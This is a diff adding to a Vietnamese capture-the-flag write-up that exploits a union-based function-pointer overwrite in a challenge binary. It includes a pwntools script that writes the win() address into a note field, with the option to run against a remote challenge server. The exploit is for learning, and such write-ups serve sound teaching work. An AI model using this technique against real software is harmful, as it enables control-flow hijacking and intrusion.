@@ -93,6 +93,9 @@ int main(void) {
 }
 ```
 - Challange này cung cấp cho em file binary + file code C.
+- Em check bảo mật của file binary thì có kết quả sau:
+![Prob](2.png)
+
 - Sau khi phân tích source code thì em hiểu qua flow của chương trình là in ra menu với 4 options là:
   + Write note
   + Run task handler
@@ -104,8 +107,45 @@ UNION -> slot
   + Tức là note[8] và handler đều lưu trữ chung 1 vùng nhớ
 - Để kiểm chứng kiến thức trên thì em sẽ đặt Breakpoint ngay phía sau hàm read() trước khi chọn Option 1 và nhập 8 bytes 'abcdefgh'
 - Và em có kết quả sau:
+![Prob](1.png)
+    + Toàn bộ vùng nhớ của slot đã bị note[8] chiếm và handler đã bị ghi đè
+    + Vậy kiến thức trên đúng
 
 - Bên cạnh đó còn có hàm win() -> sẽ đọc và in ra flag
-- Mà handler là kiểu con trỏ hàm không tham số + Option 2 sẽ thực hiện hàm mà handler trỏ tới, thì em thấy được rằng nếu ta có thể thay đổi địa chỉ ở đó thành của hàm win() thì sẽ có flag.
-- Như đã kiểm tra trước đó thì khi Write note bằng Option 1 thì ta có thể thay đổi giá trị mà handler đang lữu trữ + handler chỉ được khởi tạo trỏ tới hàm greet() 1 lần duy nhất
+- Mà handler là kiểu con trỏ hàm không tham số + Option 2 sẽ thực hiện hàm mà handler trỏ tới + handler chỉ được khởi tạo trỏ tới hàm greet() 1 lần duy nhất, thì em thấy được rằng nếu ta có thể thay đổi địa chỉ ở đó thành của hàm win() thì sẽ có flag.
   -> Vậy đây là key của bài toán
+- Vì PIE tắt nên em chỉ cần tìm địa chỉ hàm win() là 0x401296 -> chọn Option 1 để nhập vào -> chọn Option 2 để thực thi hàm win().
+- Script:
+```
+from pwn import *
+
+exe = ELF('./chall', checksec=False)
+
+context.binary = exe
+
+info = lambda msg: log.info(msg)
+sla = lambda msg, data: p.sendlineafter(msg, data)
+sa = lambda msg, data: p.sendafter(msg, data)
+sl = lambda data: p.sendline(data)
+s = lambda data: p.send(data)
+sln = lambda msg, num: sla(msg, str(num).encode())
+sn = lambda msg, num: sa(msg, str(num).encode())
+
+if args.REMOTE:
+    p = remote('45.122.249.68',10333)
+else:
+    p = process(exe.path)
+
+win_addr = 0x401296
+sla(b'> ', b'1')
+sa(b'Enter note (up to 8 bytes):', p64(win_addr))
+sla(b'> ', b'2')
+
+p.interactive()
+```
+- Trước tiên em chạy LOCAL để check thì được kết quả sau:
+![Prob](3.png)
+    + Vì 1 lí do nào đó mà flag.txt LOCAL em lại không mở được. Nhưng em biết được rằng hàm win() đã được thực thi.
+- Sau đó em chạy REMOTE thì được flag chính thức:
+![prob](4.png)
+-> Flag: W1{un10n_sl0t_c0nfus10n_pwn3d_th3_w4ll3t}
